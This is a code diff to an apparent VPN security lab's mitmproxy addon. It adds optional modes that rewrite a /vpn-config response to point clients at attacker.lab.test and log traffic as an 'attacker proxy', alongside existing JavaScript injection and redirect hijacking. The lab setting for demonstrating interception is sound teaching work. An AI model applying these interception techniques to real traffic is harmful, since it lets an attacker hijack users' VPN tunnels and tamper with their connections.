@@ -5,11 +5,24 @@
     - Faux-adblocking by blocking requests to ads.lab.test and tracker.lab.test
     - Inject /injection.js to HTTP responses
     - Change all 3XX locations to the "partner" page
+
+    Optional lab modes (enabled by environment variables):
+    - LAB_HIJACK=1: rewrite the /vpn-config response server from
+      vpn.lab.test to attacker.lab.test (tunnel hijack demo).
+    - LAB_ATTACKER=1: log each request as the attacker proxy and add the
+      X-VPNLab-Attacker: 1 header (used by run_proxy.sh attacker-start).
 """
 
 from __future__ import annotations
 
+import os
+
 import mitmproxy.http
+
+HIJACK = os.environ.get("LAB_HIJACK") == "1"
+ATTACKER = os.environ.get("LAB_ATTACKER") == "1"
+CONFIG_REWRITE_FROM = '"vpn.lab.test"'
+CONFIG_REWRITE_TO = '"attacker.lab.test"'
 
 BLOCKED_HOSTS = {"ads.lab.test", "tracker.lab.test"}
 REWRITE_MARKER = "VPNLAB-REWRITTEN"
@@ -48,6 +61,10 @@ def request(flow: mitmproxy.http.HTTPFlow) -> None:
     """Inject the interception marker and enforce the ad/tracker blocklist."""
     flow.request.headers["X-VPNLab"] = "rewritten"
 
+    if ATTACKER:
+        flow.request.headers["X-VPNLab-Attacker"] = "1"
+        print(f"[attacker] {flow.request.pretty_host}{flow.request.path}", flush=True)
+
     if _blocked_hosts(flow):
         flow.response = _blocked_response()
 
@@ -55,6 +72,12 @@ def request(flow: mitmproxy.http.HTTPFlow) -> None:
 def response(flow: mitmproxy.http.HTTPFlow) -> None:
     """Rewrite bodies, inject JavaScript, and hijack redirects."""
     flow.response.headers["X-VPNLab"] = "rewritten"
+
+    if HIJACK and flow.request.path.endswith("/vpn-config"):
+        text = flow.response.get_text()
+        text = text.replace(CONFIG_REWRITE_FROM, CONFIG_REWRITE_TO)
+        flow.response.set_text(text)
+
     location = flow.response.headers.get("Location")
     if 300 <= flow.response.status_code < 400 and location:
         if _authority_host(location).endswith(".lab.test"):
